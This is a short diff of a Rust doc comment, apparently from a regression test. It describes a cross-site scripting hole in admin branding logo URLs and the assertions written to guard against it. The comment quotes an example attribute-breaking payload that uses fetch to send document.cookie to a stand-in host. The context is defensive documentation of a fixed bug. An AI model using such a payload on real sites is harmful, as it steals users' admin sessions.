@@ -7,7 +7,7 @@
 //! `AdminBuilder::brand_logo_url` takes an arbitrary `String`, and the
 //! tenant-facing values come from org branding config, so a value like
 //! `x" onerror="fetch('//evil/'+document.cookie)` closed the `src=`
-//! attribute and ran on the page that holds the admin session (#1537).
+//! attribute and ran on the page that holds the admin session.
 //!
 //! Two assertions, because either alone is weak. The structural one is
 //! a ratchet: no branding *URL* may be marked safe again. The render
